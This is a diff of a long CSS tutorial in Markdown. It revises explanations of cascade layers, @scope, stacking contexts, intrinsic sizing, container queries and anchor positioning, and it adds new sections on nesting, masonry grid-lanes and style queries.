+   - Do not write `<svg hidden>`: the browser rule `[hidden] { display: none }` applies only to HTML elements, so the `<svg>` stays in the page and takes up space.
    - **Critical gotcha:** Inline SVG `<defs>` IDs (`<linearGradient id="glow">`, `<clipPath id="mask">`) share the **global HTML document ID namespace**! If Component A renders `<linearGradient id="grad">` and hides inside a `display: none` tab, Component B referencing `fill="url(#grad)"` goes **completely invisible/black** because `url(#grad)` resolves to the first hidden DOM node! Always prefix or scope SVG `<defs>` IDs uniquely per component/icon!
 
 ```text
@@ -4880,7 +5622,7 @@ header svg {
 3. Fix Wobbling Off-Center Rotation on an SVG Gear Sub-Group (`transform-box: fill-box`)
 
 ```text
-Scenario: Inside a `240x120` architecture diagram `<svg viewBox="0 0 240 120">`, a gear `<g class="gear">` sits at `(180, 60)`. Applying `.gear { transform: rotate(45deg); transform-origin: center; }` flings the gear off-canvas instead of spinning it in place around `(180, 60)`! Fix the CSS transform reference box.
+Scenario: Inside a `240x120` architecture diagram `<svg viewBox="0 0 240 120">`, a gear `<g class="gear">` sits at `(180, 60)`. Applying `.gear { transform: rotate(45deg); transform-origin: center; }` moves the gear to about `(162, 102)` instead of spinning it in place around `(180, 60)`! Fix the CSS transform reference box.
 ```
 
 #### 1. Baseline: Default SVG `transform-box: view-box` **Rotates Around `(120, 60)` Canvas Center!**
@@ -4957,20 +5699,24 @@ In large teams and third-party vendor integrations, specificity `(A, B, C)` is t
    - Classic descendant selectors (`.panel .title`) bleed infinitely deep into nested child components (a `.card` nested inside `.panel` accidentally inherits `.panel .title`!).
    - **`@scope (.panel) to (.slot-content)`** creates a **donut scope**: styles apply inside `.panel` *up to* `.slot-content`, stopping cleanly at the inner boundary! Furthermore, `@scope` introduces **DOM Proximity** into the cascade (right between Specificity and Source Order): when two `@scope` blocks tie on specificity, the **closer ancestor in the DOM** wins (solving light-inside-dark-inside-light nested theme cards without `!important`!).
 
+> **Diagram:** `layer-inversion` — !important Turns the Layer Order Upside Down. Normal: style attribute, unlayered, utilities, components, reset. With `!important`: style attribute, reset, components, utilities, unlayered.
+
 ```text
 Example 1: Complete Modern Author Cascade Precedence (Top Wins!)
 
-  1. @layer reset      { ... !important }   <-- HIGHEST (!important INVERTS layer order!)
-  2. @layer components { ... !important }
-  3. @layer utilities  { ... !important }
-  4. Unlayered         { ... !important }
+  1. Inline style="... !important"          <-- HIGHEST author priority
+  2. @layer reset      { ... !important }   <-- !important INVERTS layer order!
+  3. @layer vendor     { ... !important }
+  4. @layer components { ... !important }
+  5. @layer utilities  { ... !important }
+  6. Unlayered         { ... !important }
   -----------------------------------------
-  5. Inline style="..." (normal)
-  6. Unlayered normal CSS                   <-- Beats every normal @layer!
-  7. @layer utilities  (normal)             <-- (0,1,0) here beats (1,9,9) in components!
-  8. @layer components (normal)
-  9. @layer vendor     (normal)
- 10. @layer reset      (normal)             <-- LOWEST author priority
+  7. Inline style="..." (normal)
+  8. Unlayered normal CSS                   <-- Beats every normal @layer!
+  9. @layer utilities  (normal)             <-- (0,1,0) here beats (1,9,9) in components!
+ 10. @layer components (normal)
+ 11. @layer vendor     (normal)
+ 12. @layer reset      (normal)             <-- LOWEST author priority
   (Specificity -> @scope Proximity -> Source Order ONLY break ties WITHIN the same layer!)
 ```
 
@@ -5024,7 +5770,41 @@ console.log(
 
 > **Warning**
 >
-> Audit DevTools' **Layers** panel whenever adopting `@layer`: every global reset and base stylesheet **must** sit inside `@layer reset` / `@layer base`, otherwise unlayered reset rules will overpower your layered utilities!
+> Open the cascade layers view in DevTools (Chrome: **Elements → Styles → Toggle CSS layers view**) whenever adopting `@layer`: every global reset and base stylesheet **must** sit inside `@layer reset` / `@layer base`, otherwise unlayered reset rules will overpower your layered utilities!
+
+#### Native CSS Nesting
+
+1. Nesting works in all browsers since December 2023, so a preprocessor is no longer needed for it. `&` stands for the parent selector.
+2. `& .title` and `.title` mean the same inside a rule. Write `&` when there must be **no** space: `&:hover`, `&.is-open`. Without it, `:hover` alone means "any hovered descendant".
+3. `.dark &` puts an ancestor in front: the parent rule inside a `.dark` element.
+4. `@media`, `@container`, `@supports` and `@layer` can be nested too, so a component keeps its breakpoints next to its styles.
+5. Two differences from Sass: `&__title` does **not** build the class name `.card__title`, and `&` has the specificity of `:is()` (Topic 6).
+6. Keep nesting to two levels. Deep nesting repeats the HTML structure in the selector, and that is the coupling that `@layer` and BEM try to avoid.
+
+```css
+.card {
+    padding: 1rem;
+
+    & .card-title {
+        margin: 0;
+    }
+    &:hover {
+        border-color: #38bdf8;
+    }
+    [data-theme="dark"] & {
+        background: #11151a;
+    }
+    @media (width >= 48rem) {
+        padding: 1.5rem;
+    }
+}
+```
+
+#### `revert-layer`: Go Back One Layer
+
+1. `color: revert-layer` removes the current layer's opinion for this property. The value from the next lower layer applies, as if your layer had not set it.
+2. Example: `@layer theme` colors all links, but `.plain-link { color: revert-layer; }` in the same layer returns to the color from `@layer base`.
+3. Compare: `revert` goes back to the user or browser styles and skips all your layers. `unset` ignores the cascade and uses the inherited or initial value.
 
 ### Questions
 
@@ -5060,7 +5840,7 @@ In flat unlayered CSS, `(0, 1, 0)` loses to `(1, 3, 2)` regardless of file order
 }
 ```
 
-#### 2. Optimal: Establish `@layer reset, vendor, components, utilities;` Contract ** `(0, 1, 0)` Beats `(1, 3, 2)` Cleanly**
+#### 2. Optimal: Establish `@layer reset, vendor, components, utilities;` Contract **`(0, 1, 0)` Beats `(1, 3, 2)` Cleanly**
 
 Import or wrap the vendor stylesheet inside `@layer vendor` and place your override in `@layer components` or `@layer utilities`.
 
@@ -5146,7 +5926,7 @@ Inside `@scope (.theme-light)` vs `@scope (.theme-dark)`, equal-specificity rule
 /* Hop distance to <p>: .theme-light = 1 hop, .theme-dark = 2 hops -> 1 hop wins regardless of rule order! */
 ```
 
-3. Donut Scoping (`@scope (.accordion-panel) to (.embedded-preview)`) Preventing Typography Bleed Into Live Sandboxes
+3. Donut Scoping (`@scope (.prose) to (.demo-stage)`) Preventing Typography Bleed Into Live Demos
 
 ```text
 Scenario: A documentation `.prose` container styles `p`, `ul`, and `table` with generous article margins. Inside `.prose`, live UI demo boxes `.demo-stage` get corrupted by `.prose ul` and `.prose table` rules! Stop `.prose` styles at the `.demo-stage` boundary without writing reset overrides for every tag.
@@ -5185,7 +5965,8 @@ The `to (.demo-stage)` limit carves a clean hole out of `.prose` so zero prose r
         <ul class="nav-pills"><li>Tab 1</li></ul>
     </div>
 </article>
-<!-- Verified: .prose ul matches outer lists ONLY; .demo-stage interior is 100% untouched! -->
+<!-- .prose ul matches outer lists ONLY; no rule selects anything inside .demo-stage -->
+<!-- Limit: @scope stops selectors, not inheritance. If .prose itself sets color or font, .demo-stage still inherits it -->
 ```
 
 ```css
@@ -5279,6 +6060,13 @@ console.log(JSON.stringify(matchNthOfSelector(tableRows, (r) => r.visible, 2, 0)
 >
 > In Safari/WebKit, setting `ul { list-style: none; }` removes the implicit `list` role from `<ul>` in VoiceOver (an intentional heuristic against 2000s nav-list overuse)! Whenever you set `list-style: none` on a genuine semantic list, add `<ul role="list">` explicitly in HTML — or keep native list markers and style them cleanly with `li::marker`!
 
+#### What `:has()` Cannot Do
+
+1. `:has()` cannot contain another `:has()`, and it cannot contain a pseudo-element such as `::before`. The browser drops such a rule completely.
+2. If one selector in a normal selector list is invalid, the **whole rule** is dropped. Put rules that use new selectors in their own rule, or use `@supports selector(:has(a))`.
+3. `:has()` sees the DOM, not the layout: "has a child that wraps to a second line" is not possible. For sizes use container queries (Topic 28).
+4. `:not(:has(img))` and `:has(:not(img))` are different. The first means "contains no image at all". The second means "contains at least one element that is not an image".
+
 ### Questions
 
 1. Self-Adapting Card & Form Field Architecture With `:has()` (Zero Prop-Drilling Classes)
@@ -5329,7 +6117,7 @@ Let CSS inspect child `<figure>`, adjacent `+ .eyebrow-sub`, and descendant `:us
 
 <div class="form-row">
     <label for="cluster-slug">Cluster slug</label>
-    <input id="cluster-slug" name="slug" pattern="[a-z0-9-]+" required />
+    <input id="cluster-slug" name="slug" pattern="[a-z0-9\-]+" required />
 </div>
 <!-- Omitting <figure> automatically collapses .feature-card back to single-column block! -->
 ```
@@ -5485,7 +6273,7 @@ Two invisible engine boundaries govern why boxes stop collapsing margins or wrap
    - **`z-index` is NOT global!** Every Stacking Context flattens all of its descendants into an **atomic layer** before comparing against sibling boxes outside that context — exactly like nested folder version numbers (`1.99999` still sorts before `2.0`!).
    - **Properties that silently create a new Stacking Context (even without `z-index`!):**
      1. Root `<html>`.
-     2. `position: relative | absolute | fixed | sticky` **with `z-index` other than `auto`**.
+     2. `position: fixed | sticky` **always**, even with `z-index: auto`; `position: relative | absolute` only **with `z-index` other than `auto`**.
      3. Flex or Grid **child** with `z-index` other than `auto` (even if `position: static`!).
      4. **`opacity` less than `1`** (e.g. `opacity: 0.99`!).
      5. Any non-`none` **`transform`, `translate`, `scale`, `rotate`, `filter`, `backdrop-filter`, `perspective`, `clip-path`, or `mask`**.
@@ -5498,6 +6286,8 @@ Two invisible engine boundaries govern why boxes stop collapsing margins or wrap
    5. In-flow, non-positioned **inline-level** descendants & text!
    6. Positioned descendants with `z-index: auto` or `z-index: 0` (plus `opacity < 1` / `transform` contexts).
    7. Child stacking contexts with **positive `z-index`** (`1`, `2`, …).
+
+> **Diagram:** `stacking-tree` — z-index 99999 Loses Because It Is Compared Only Inside Its Own Card. page → card A (level 0) holds the tooltip with 99999; card B has level 1; 0 < 1, so card B covers both.
 
 ```text
 Example 1: Why `z-index: 99999` Loses to `z-index: 1` Across Sibling Stacking Contexts
@@ -5649,9 +6439,9 @@ Even an identity `transform: translateY(0)` left behind by `forwards` keeps ever
 }
 ```
 
-#### 2. Optimal: End `@keyframes` at `transform: none` (or Elevate Active Row via `:has()` / Top-Layer `popover`) **Menu Paints Above All Siblings**
+#### 2. Optimal: Remove `forwards` (or Elevate Active Row via `:has()` / Top-Layer `popover`) **Menu Paints Above All Siblings**
 
-Ending the entrance keyframe at `transform: none` (or removing `forwards` when resting state matches defaults) tears down the temporary stacking context once entrance finishes — and `.metric-row:has(:focus-within) { position: relative; z-index: 2; }` or Top-Layer `popover` guarantees active overlays always rise on top!
+Remove `forwards`. The last keyframe is the same as the normal resting state, so nothing changes visually, and the stacking context disappears when the animation ends. Changing only the last keyframe to `transform: none` is **not** enough: while a `forwards` animation holds `transform` or `opacity`, the browser treats the element as if it had `will-change` for them, and the stacking context stays. For extra safety, `.metric-row:has(:focus-within) { z-index: 2; }` or a Top-Layer `popover` keeps the open menu on top.
 
 ```html
 <div class="metric-row">
@@ -5661,7 +6451,7 @@ Ending the entrance keyframe at `transform: none` (or removing `forwards` when r
 <div class="metric-row">
     <span>Row 2</span>
 </div>
-<!-- Entrance finishes at transform: none; active row elevates cleanly above siblings -->
+<!-- After 200ms no animation is active, so no stacking context is left; active row elevates above siblings -->
 ```
 
 ```css
@@ -5672,13 +6462,13 @@ Ending the entrance keyframe at `transform: none` (or removing `forwards` when r
     }
     to {
         opacity: 1;
-        transform: none; /* Releases stacking context & containing-block hijack after 200ms! */
+        transform: none;
     }
 }
 
 .metric-row {
     position: relative;
-    animation: fadeInClean 200ms ease;
+    animation: fadeInClean 200ms ease; /* no `forwards`: the effect ends, and so does the stacking context */
 }
 
 .metric-row:has(:focus-within),
@@ -5786,7 +6576,7 @@ Example 1: `inline-size: fit-content` Across Three Container Widths
 >
 > **Picture it — vacuum bag vs rigid suitcase**
 >
-> `width: 100%` stretches across the entire trunk even for a single pair of socks. `max-content` lays a fishing rod flat without bending it, poking straight out the car window. **`fit-content`** shrinks snug around a small jacket, and smoothly folds a long coat whenever the trunk gets narrow. And **logical properties** replace *"bolted to the driver-side door"* (`margin-left`) with *"next to the steering wheel"* (`margin-inline-start`) so the dashboard works in both New York and Tokyo/Cairo without rebuilding the car.
+> `width: 100%` stretches across the entire trunk even for a single pair of socks. `max-content` lays a fishing rod flat without bending it, poking straight out the car window. **`fit-content`** shrinks snug around a small jacket, and smoothly folds a long coat whenever the trunk gets narrow. And **logical properties** replace *"bolted to the driver-side door"* (`margin-left`) with *"next to the steering wheel"* (`margin-inline-start`) so the dashboard works in both New York and Tokyo without rebuilding the car.
 
 > **Interactive animation:** `t26-intrinsic-logical`
 
@@ -5806,7 +6596,23 @@ console.log(solveFitContent(90, 420, 60));  // 90  (floors at min-content)
 
 > **Tip**
 >
-> Have a `<figure>` with a `320px` screenshot and a `700px`-long `<figcaption>` sentence that pushes `<figure>` way wider than the image? Set **`figure { inline-size: min-content; }`** (with `img { max-inline-size: none }` or `inline-size: 320px`): the `320px` image becomes the widest unbreakable item (`min-content`), forcing `<figcaption>` to wrap neatly at the exact `320px` width of whatever image sits above it!
+> Have a `<figure>` with a `320px` screenshot and a `700px`-long `<figcaption>` sentence that pushes `<figure>` way wider than the image? Set **`figure { inline-size: fit-content; }`** and **`figcaption { contain: inline-size; }`**. Inline-size containment makes the caption report a width of `0`, so only the image decides how wide the figure is, and the caption wraps at exactly that width. Question 2 shows why the well-known `min-content` trick breaks.
+
+#### `field-sizing`, `stretch` and Other New Sizes
+
+1. **`field-sizing: content`:** An `<input>`, `<textarea>` or `<select>` grows with its content. No more JavaScript that copies `scrollHeight`. In all browsers since June 2026. Always set limits, or an empty input becomes very narrow and a long text becomes very tall.
+2. **`inline-size: stretch`:** Fills the available space **including margins**. With `width: 100%` and `margin: 0 20px` in a 300px parent, a button is 300px wide plus 40px margins and overflows; with `stretch` it is 260px. Chrome 138, Firefox 146, Safari 27.
+3. **`contain: inline-size`:** The element ignores its content when the parent asks how wide it wants to be (used in Question 2).
+4. **`calc-size()`** and **`interpolate-size`:** Calculate with and animate to `auto`. Chromium only (Topic 31).
+
+```css
+textarea {
+    field-sizing: content;
+    inline-size: 100%;
+    min-block-size: 4lh;  /* four lines when empty */
+    max-block-size: 12lh; /* then it scrolls */
+}
+```
 
 ### Questions
 
@@ -5883,7 +6689,7 @@ Replace every physical `left`/`right` with `inline-start`/`inline-end` and mirro
 
 > **Interactive animation:** `q26-logical-rtl`
 
-2. Auto-Wrap `<figcaption>` Strictly to Unknown Variable Image Width (`min-content` Trick)
+2. Auto-Wrap `<figcaption>` Strictly to Unknown Variable Image Width (`contain: inline-size`)
 
 ```text
 Scenario: Authors upload diagrams of varying widths (`280px`, `440px`, `520px`) inside `<figure><img><figcaption>Long 3-sentence caption...</figcaption></figure>`.
@@ -5907,21 +6713,21 @@ Goal: Without hardcoding pixel widths per figure, force `<figcaption>` to wrap t
 }
 ```
 
-#### 2. Optimal: `display: table` / `inline-size: min-content` With `max-inline-size: 100%` **Caption Matches Image Width**
+#### 2. Optimal: `inline-size: fit-content` + `contain: inline-size` on the Caption **Caption Matches Image Width**
 
-Inside `inline-size: min-content; max-inline-size: 100%` (or Grid `grid-template-columns: min-content`), the unbreakable `<img>` sets the `min-content` ceiling, and `<figcaption>` wraps cleanly underneath at that exact width!
+The popular answer is `figure { inline-size: min-content }`. It fails together with the usual `img { max-inline-size: 100% }` reset: an image with a percentage maximum counts as `0` when the browser computes `min-content`, so the figure shrinks to the longest caption word (measured: 74px instead of 280px). Instead, let the figure shrink-wrap with `fit-content` and take the caption out of the calculation with `contain: inline-size`.
 
 ```html
 <figure class="fig-tight">
     <img src="/diag-280.svg" width="280" height="180" alt="Shard ring" />
     <figcaption>Consistent hashing ring distributing 1,024 virtual tokens across three physical storage nodes.</figcaption>
 </figure>
-<!-- Desktop: figure + caption both measure exact 280px wide! On 240px screen: shrinks safely to 240px -->
+<!-- Measured: figure and caption are 280px wide; in a 240px container both shrink to 240px -->
 ```
 
 ```css
 .fig-tight {
-    inline-size: min-content;
+    inline-size: fit-content;
     max-inline-size: 100%;
     margin-inline: auto;
 }
@@ -5933,6 +6739,7 @@ Inside `inline-size: min-content; max-inline-size: 100%` (or Grid `grid-template
 }
 
 .fig-tight figcaption {
+    contain: inline-size; /* The caption no longer influences the width of the figure */
     margin-block-start: 0.5rem;
     font-size: 0.875rem;
     color: #94a3b8;
@@ -6009,6 +6816,8 @@ Basic CSS Grid aligns direct children of a grid container; **Advanced CSS Grid**
    - Default children sit in `grid-column: content;` (`content-start / content-end`), wide figures span `grid-column: popout;`, and edge-to-edge banners span `grid-column: full;` — **zero `100vw` bugs, zero extra wrapper `<div>`s**!
 3. **`grid-auto-flow: dense` Visual-vs-Keyboard Warning:** `dense` backfills small items into earlier empty gaps left by large `span 2` items — fine for non-interactive photo collages, **forbidden for interactive buttons/cards** because keyboard `Tab` jumps backward and forward erratically across the screen (WCAG 2.4.3 Focus Order violation)!
 
+> **Diagram:** `subgrid-rows` — subgrid: The Cards Share the Row Heights of Their Parent. Separate grids: titles of 28px and 66px push the text to different heights. Subgrid: both cards use the 66px title row.
+
 ```text
 Example 1: Named-Line Breakout Grid (`full`, `popout`, `content`)
 
@@ -6022,7 +6831,7 @@ Example 1: Named-Line Breakout Grid (`full`, `popout`, `content`)
   .banner    --> grid-column: full      (100% edge-to-edge without 100vw scrollbar overflow!)
 ```
 
-> **Analogy**  shelves
+> **Analogy** 📚
 >
 > **Picture it — continuous wall-mounted shelf brackets (`subgrid`)**
 >
@@ -6057,6 +6866,29 @@ console.log(
 > **Warning**
 >
 > Every time you add a 4th direct child inside a `grid-row: span 3; grid-template-rows: subgrid` card without updating `span 3` → `span 4`, children #3 and #4 pile on top of each other in the final row track! Group variable optional badges inside one of the 3 structural wrappers (`<header>`, `<div class="card-body">`, `<footer>`).
+
+#### Grid Lanes: The Native Masonry Layout
+
+1. A masonry layout has columns of equal width, but each item moves up into the shortest column, like on photo sites. Normal grid cannot do it, because every item starts at a row line.
+2. After years of discussion the syntax is **`display: grid-lanes`** with the usual `grid-template-columns`. The name `masonry` was an experiment and is not the final value.
+3. At the end of 2026 only Safari has shipped it (first in version 26.4). Chromium and Firefox are working on it.
+4. Good fallback: normal grid with `align-items: start`. The page has gaps, but the order is correct.
+5. The browser places each item in the lane that is shortest, so the visual order differs from the HTML order. For a photo wall this is fine; for search results or steps it is not.
+
+```css
+.photo-wall {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(min(100%, 15rem), 1fr));
+    gap: 1rem;
+    align-items: start;
+}
+
+@supports (display: grid-lanes) {
+    .photo-wall {
+        display: grid-lanes;
+    }
+}
+```
 
 ### Questions
 
@@ -6296,6 +7128,8 @@ Viewport `@media` queries only know how wide the **entire browser window** is (`
 4. **Container Style Queries (`@container style(--variant: featured)`):**
    - Query computed CSS custom property values on an ancestor container, letting `<article style="--tone: warning">` toggle multi-property child badges, borders, and icons from one semantic custom-property token!
 
+> **Diagram:** `container-query` — One Screen, Two Slots: Only a Container Query Sees the Difference. 1440px window: the 860px slot gets the wide card, the 280px slot gets the stacked card.
+
 ```text
 Example 1: Same `<ArticleCard>` Rendered Twice on One `1440px` Desktop Page
 
@@ -6332,13 +7166,36 @@ console.log(resolveCardLayout(1440, 300, "container")); // compact-stack (FITS 3
 ```
 
 - **Strength — True write-once drop-anywhere components.** Drop `<MediaCard>` into a 1-col sidebar, 3-col grid, or full-width hero slot and it picks compact stack, horizontal split, or featured banner layout automatically.
-- **Weakness — `container-type: inline-size` establishes layout, style, and inline-size containment (creating a new Stacking Context and `position: fixed` containing block!).** Keep `popover` / `<dialog>` Top-Layer overlays in mind if tooltips live inside query containers.
+- **Weakness — `container-type: inline-size` changes how the element is sized.** It applies style and inline-size containment and starts an independent formatting context: the content no longer influences the width, child margins do not collapse through it, and it cannot be a `subgrid` (Topic 45). Older articles also say that it creates a stacking context and traps `position: fixed`; that was true for the first browser versions, but the layout containment was removed from the specification, and current browsers no longer do it.
 
 > **Warning**
 >
 > Two classic `@container` beginner bugs:
 > 1. Putting `container-type: inline-size` on `.card` and then writing `@container (inline-size >= 400px) { .card { ... } }` — **never matches**, because `.card` cannot query itself! Wrap `.card` inside `.card-wrap { container: card / inline-size; }`.
 > 2. Putting `container-type: inline-size` on a **flex item without `flex: 1` or explicit width**: because inline-size containment ignores intrinsic child width when sizing the container itself, an unflexed flex item with `container-type: inline-size` collapses to **`0px` wide**! Always put `container-type: inline-size` on a grid cell or stretched/flexed wrapper (`inline-size: 100%` / `flex: 1`).
+
+#### Style Queries Are Ready, Scroll-State Queries Are Coming
+
+1. **Style queries for custom properties** work in all browsers since May 2026 (Firefox 151 was the last). Every element is a style container by default.
+2. Comparisons such as `@container style(--level > 3)` are newer: Chrome 142 and Firefox 151, not Safari yet. Test for exact values if you need all browsers.
+3. A query for a normal property, such as `style(display: grid)`, is still not available. Only custom properties work.
+4. **Scroll-state queries** ask the container about scrolling: `stuck`, `snapped`, `scrollable` and `scrolled`. Chromium only at the end of 2026 (Chrome 133). Use them for decoration.
+5. **Name-only queries:** `@container card { ... }` matches whenever a container with that name is an ancestor (all browsers since May 2026).
+
+```css
+.site-header {
+    position: sticky;
+    inset-block-start: 0;
+    container: site-header / scroll-state;
+}
+
+/* A container cannot style itself, so the shadow goes on an inner element */
+@container site-header scroll-state(stuck: top) {
+    .site-header-inner {
+        box-shadow: 0 4px 12px rgb(0 0 0 / 0.3);
+    }
+}
+```
 
 ### Questions
 
@@ -6520,6 +7377,7 @@ Requires consumers to remember three synchronized child classes (`.banner--criti
 Style queries match descendants whenever a container's computed custom property matches `--status: critical` (note: style queries work on *any* element automatically without needing `container-type: inline-size`!).
 
 ```html
+<!-- The style query reads --status; data-status keeps the accent color working in browsers without style queries -->
 <aside class="status-banner" data-status="critical" style="--status: critical">
     <span class="status-badge">Alert</span>
     <p>Replication lag exceeded 30s.</p>
@@ -6547,6 +7405,45 @@ Style queries match descendants whenever a container's computed custom property 
 }
 ```
 
+4. Design Decision: Media Query, Container Query, or No Query at All?
+
+```text
+Decide for each case and give one reason:
+  1. The page switches from a bottom tab bar to a left sidebar on wide screens.
+  2. A product card appears in a sidebar, in a grid and in a search result.
+  3. A list of tags should use as many columns as fit.
+  4. A heading in a card should be a little smaller when the card is narrow.
+  5. Animations should stop for users who get dizzy.
+```
+
+#### 1. Baseline: `@media` for Everything **Works Until a Component Moves**
+
+With only viewport queries, case 2 breaks as soon as the same card is used in a narrow column on a wide screen. Teams then add classes such as `.card--in-sidebar`, one for each new place.
+
+```css
+@media (width >= 48rem) {
+    .card { grid-template-columns: 140px 1fr; } /* also in a 260px sidebar */
+}
+```
+
+#### 2. Optimal: Ask "What Does the Decision Depend On?" **Five Different Answers**
+
+1. Depends on the screen: **`@media (width >= 60rem)`**. The page shell is the only thing that is really as wide as the viewport.
+2. Depends on the space of the component: **`@container`** on the slot around the card.
+3. Depends only on the content width: **no query**. `repeat(auto-fill, minmax(min(100%, 10rem), 1fr))` or `flex-wrap: wrap`.
+4. A smooth change, not a switch: **a container unit** in `clamp()`, for example `clamp(1rem, 4cqi, 1.5rem)`.
+5. Depends on the user: **`@media (prefers-reduced-motion: reduce)`**. Container queries do not know the user's settings.
+
+```css
+.card-slot { container: card / inline-size; }
+
+@container card (inline-size >= 24rem) {
+    .card { grid-template-columns: 140px minmax(0, 1fr); }
+}
+.card-title { font-size: clamp(1rem, 4cqi, 1.5rem); }
+.tags { display: grid; grid-template-columns: repeat(auto-fill, minmax(min(100%, 10rem), 1fr)); }
+```
+
 ---
 
 <a id="29-anchor-positioning-and-overlays"></a>
@@ -6563,13 +7460,15 @@ Style queries match descendants whenever a container's computed custom property 
 Promoting a `[popover]` or `<dialog>` to the browser **Top Layer** (Topic 20) frees it from `overflow: hidden` and `z-index` traps — yet by default, a Top-Layer popover sits in the middle of the viewport because it is no longer a child of a `position: relative` button! Historically, tethering a menu to a button and flipping it upward near the bottom of the screen required 15 KB JavaScript positioning engines (Popper / Floating UI) polling `getBoundingClientRect()` on every scroll frame. **CSS Anchor Positioning** solves tethering, sizing, and viewport-collision flipping natively on the browser's layout engine!
 
 1. **Two-Line Declarative Tethering (`anchor-name` + `position-anchor`):**
-   - Give the trigger element a dashed-ident name: **`.trigger { anchor-name: --profile-btn; }`** (note: when paired with HTML `popovertarget`, modern browsers even wire an **implicit anchor** automatically!).
+   - Give the trigger element a dashed-ident name: **`.trigger { anchor-name: --profile-btn; }`**. A popover opened with `popovertarget` (or `commandfor`) does not need this: its button is already the **implicit anchor**.
    - Attach any `position: fixed` or `position: absolute` (including Top-Layer `[popover]`) element to it via **`.menu { position: fixed; position-anchor: --profile-btn; }`**.
 2. **Two Ergonomic Placement Models (`position-area` vs `anchor()`):**
    - **3×3 Grid Placement (`position-area`):** Imagine a 3×3 tic-tac-toe grid drawn around the anchor element (`block-start` / `center` / `block-end` × `inline-start` / `center` / `inline-end`). Writing **`position-area: block-end span-inline-end;`** places the menu directly **below** the button, aligned with its left (`inline-start`) edge and allowed to grow rightward!
    - **Exact Edge Math (`anchor()` & `anchor-size()`):** Reference exact anchor edges inside `inset` properties (`top: calc(anchor(bottom) + 8px); left: anchor(left);`) and match the trigger's exact width on combobox dropdowns via **`min-inline-size: anchor-size(width);`**!
 3. **Automatic Viewport Collision Flipping (`position-try-fallbacks`):**
    - **`position-try-fallbacks: flip-block, flip-inline, flip-block flip-inline;`** tells the browser: if placing the menu below the button (`block-end`) would overflow the bottom of the viewport, **automatically flip it above the button (`block-start`)** — updating live at 120 fps during scrolling with **zero main-thread JavaScript**!
+
+> **Diagram:** `position-area` — position-area: Nine Cells Around the Button. 3×3 cells around the button; the menu uses the two cells below it; `flip-block` moves it above.
 
 ```text
 Example 1: The 3×3 `position-area` Grid Around an Anchor Button
@@ -6612,7 +7511,7 @@ console.log(JSON.stringify(pickAnchorPlacement({ top: 700, bottom: 740 }, 160, 8
 ```
 
 - **Strength — Zero scroll-lag detachment.** Because anchor coordinates resolve natively inside the browser's layout/compositor pass, anchored menus never lag a frame behind fast trackpad scrolling the way JS `scroll` listeners do.
-- **Weakness — Progressive enhancement fallback needed for older engines.** Wrap anchor rules in `@supports (anchor-name: --a)` and keep a clean centered or `position: absolute` fallback for legacy browsers.
+- **Weakness — Young feature, so a fallback is still needed.** The core shipped in Chrome 125, Safari 26 and Firefox 147 (January 2026), and Baseline counts the whole feature as newly available only since December 2026. Wrap anchor rules in `@supports (anchor-name: --a)` and keep a clean centered or `position: absolute` fallback.
 
 > **Tip**
 >
@@ -6693,16 +7592,16 @@ Combine declarative HTML `popovertarget` with CSS Anchor Positioning and a grace
 
 > **Interactive animation:** `q29-anchor-flip`
 
-2. Fix the Top-Layer `[popover]` `margin: auto` Centering Conflict With Anchor Positioning
+2. Fix the Top-Layer `[popover]` `margin: auto` Centering Conflict With `anchor()`
 
 ```text
-Scenario: You set `position-anchor: --btn; position-area: block-end;` on a `<div popover>` tooltip, yet in Chrome/Safari the tooltip sits awkwardly centered or stretched instead of hugging `--btn`!
-Identify the User-Agent stylesheet property on `[popover]` causing this and fix it.
+Scenario: You set `top: anchor(bottom); left: anchor(left);` on a `<div popover>` tooltip. The button is at the top left, but the tooltip appears near the middle of the screen.
+Identify the User-Agent stylesheet property on `[popover]` causing this and fix it. Why does the same mistake do no harm with `position-area`?
 ```
 
-#### 1. Baseline: Unreset User-Agent `margin: auto; inset: 0` on `[popover]` **Tooltip Floats Off-Anchor**
+#### 1. Baseline: `anchor()` Without Resetting `margin: auto; inset: 0` **Tooltip Floats Off-Anchor**
 
-Browser User-Agent stylesheets declare `[popover] { position: fixed; inset: 0; margin: auto; }` to center unanchored popovers by default!
+Browser User-Agent stylesheets declare `[popover] { position: fixed; inset: 0; margin: auto; }` to center popovers. You changed `top` and `left`, but `right: 0`, `bottom: 0` and `margin: auto` are still active, so the box is centered in the rectangle between the anchor point and the bottom right corner of the screen.
 
 ```html
 <button class="help-btn" popovertarget="help-tip" type="button">?</button>
@@ -6713,14 +7612,16 @@ Browser User-Agent stylesheets declare `[popover] { position: fixed; inset: 0; m
 .help-btn { anchor-name: --help; }
 .tip-bug {
     position-anchor: --help;
-    position-area: block-end center;
-    /* BUG: forgot `margin: 0; inset: auto;` -> UA `margin: auto` pulls box away! */
+    top: anchor(bottom);
+    left: anchor(left);
+    /* BUG: UA `margin: auto` + `right: 0; bottom: 0` still center the box.
+       Measured in a 1200x800 window, button at x=300, y=100 (30px high): tooltip at x=710, y=455 */
 }
 ```
 
-#### 2. Optimal: Reset `margin: 0` (and `inset: auto` When Using Explicit `anchor()`) **Snaps Flush to Anchor**
+#### 2. Optimal: Use `position-area`, or Reset `inset` and `margin` Before `anchor()` **Snaps Flush to Anchor**
 
-Clearing `margin: 0` (plus a small `margin-block: 6px` gap that flips automatically with `flip-block`!) lets `position-area` snap cleanly to the anchor cell.
+With `position-area`, the browser treats `auto` margins and insets as `0` inside the chosen cell, so the default centering cannot win. It is also shorter. Add a real `margin-block: 6px` for the gap; the space stays on the correct side when `flip-block` turns the box over. If you need exact edges with `anchor()`, write `inset: auto; margin: 0;` first.
 
 ```html
 <button class="help-btn" popovertarget="help-tip" type="button" aria-label="Shard limit help">?</button>
@@ -6733,11 +7634,19 @@ Clearing `margin: 0` (plus a small `margin-block: 6px` gap that flips automatica
 }
 
 .tip-clean {
-    margin: 0;
-    margin-block: 6px; /* Flips cleanly from top-gap to bottom-gap when flip-block engages! */
+    margin-block: 6px; /* 6px gap above and below, so it also works after flip-block */
     position-anchor: --help;
     position-area: block-end center;
     position-try-fallbacks: flip-block, flip-inline;
+}
+
+/* Same result with exact edges: reset the centering first */
+.tip-exact {
+    inset: auto;
+    margin: 0;
+    position-anchor: --help;
+    top: calc(anchor(bottom) + 6px);
+    left: anchor(left);
 }
 ```
 
@@ -6959,7 +7868,7 @@ Declare `translate: -50% -50%` and animate `scale: 1.08` independently!
 2. Accessible Two-Sided 3D Flipping Study Flashcard (Avoiding the `overflow: hidden` Flattening Bug!)
 
 ```text
